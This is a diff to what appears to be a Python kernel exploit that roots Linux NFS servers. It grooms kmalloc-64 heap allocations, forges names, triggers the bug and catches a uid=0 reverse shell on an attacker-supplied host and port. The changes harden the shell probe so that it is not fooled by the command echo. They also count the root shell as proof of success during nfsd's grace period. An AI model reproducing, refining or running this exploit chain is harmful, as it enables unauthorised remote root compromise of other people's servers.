@@ -81,7 +81,9 @@ WHAT THIS FILE IS
            TF_SHELL_TIMEOUT seconds to accept/probe; TF_SHELL_INTERACTIVE=1
            relays our stdin/stdout to it.  nfs2root.py sets both TF_PAYLOAD=shell
            and TF_SHELL_INTERACTIVE=1 as soon as --shell-host/--shell-port are
-           given, so CLI users never spell the payload out.
+           given, so CLI users never spell the payload out.  The accepted
+           uid=0 shell is itself the proof (the p file may be unreadable during
+           nfsd's grace period).
 
   The ATTACK path needs no privilege: connect, prime, vote, forge, trigger.
   TF_KC=1 only INSTRUMENTS (reads /proc/kcore + /proc/kallsyms before
@@ -146,8 +148,8 @@ SHELL_INTERACTIVE = os.environ.get("TF_SHELL_INTERACTIVE", "0") in (
 # Armed once in main(), before any grooming: the callback config must be on
 # the export BEFORE the critical window.  Writing it via NFS right before the
 # trigger opens new TCP connections, whose nfsd4_conn allocations (kmalloc-64)
-# can take P/P+0x40/P+0x80 and destroy the forged names (measured: first
-# shell-mode run missed right after closing X).
+# can take P/P+0x40/P+0x80 and disturb the forged names.  The chain is the
+# same as the measured id-mode one only if nothing allocates after post_gate.
 SHELL_LS = None
 # Pre-trigger failures (slide lottery, march miss, gate, ...) are retried with
 # a completely fresh chain: no trigger was sent, so the server state is still
@@ -2124,8 +2126,11 @@ def shell_arm():
     return ls, port
 
 
+# The marker is printed by expansion (printf), so the command echo readline
+# sends back contains "__TF2_SHELL_%s__" but not the marker itself.  Matching
+# the literal marker used to fire on the echo, before id's output arrived.
 SHELL_PROBE = ("id; grep -E '^(Uid|Gid|CapEff):' /proc/self/status; "
-               "uname -r; echo __TF2_SHELL_OK__\n")
+               "uname -r; printf '__TF2_SHELL_%s__\\n' OK\n")
 
 
 def _tty_relay(c):
@@ -2539,22 +2544,33 @@ def run_endgame(ch, args):
             proof, proof_src = txt, src
             break
     sh_text = shell_take(ls) if ls is not None else None
+    sh_root = bool(sh_text) and "uid=0" in sh_text
     rec("trigger", closed=True, latency=round(time.time() - t_trig, 3),
-        proof=proof, proof_src=proof_src, shell=bool(sh_text))
-    stage("trigger", bool(proof))
+        proof=proof, proof_src=proof_src, shell=bool(sh_text), shell_root=sh_root)
+    # In shell mode the authenticated root shell IS the proof: a helper that
+    # fires during nfsd's 90 s grace leaves p unreadable over NFS (OPEN is
+    # refused), but the callback still reaches us.
+    stage("trigger", bool(proof) or sh_root)
     [s.close() for s in NM]
     GX.close()
-    if proof:
-        _banner(proof)
-        rec("root", id=proof.splitlines()[0], proof_src=proof_src,
-            caps=next((ln.strip() for ln in proof.splitlines()
+    banner = proof
+    if not banner and sh_root:
+        idl = next((ln for ln in sh_text.splitlines() if ln.startswith("uid=0")), "")
+        capl = next((ln.strip() for ln in sh_text.splitlines()
+                     if ln.startswith("CapEff")), "")
+        banner = "\n".join(x for x in (idl, capl) if x)
+    if banner:
+        _banner(banner)
+        rec("root", id=banner.splitlines()[0], proof_src=proof_src,
+            shell=sh_root,
+            caps=next((ln.strip() for ln in banner.splitlines()
                        if ln.startswith("CapEff")), ""))
-        log("full proof (read via %s):" % proof_src)
-        log(proof)
+        log("full proof (read via %s):" % (proof_src or "shell"))
+        log(banner)
     else:
         log("[!] trigger sent, no proof appeared (local or NFS read)")
     if ls is not None:
-        ok = bool(proof) and bool(sh_text) and "uid=0" in sh_text
+        ok = sh_root
         log("[SH] shell mode: %s" % ("ROOT SHELL OK" if ok else "FAILED"))
         return 0 if ok else 7
     return 0 if proof else 7
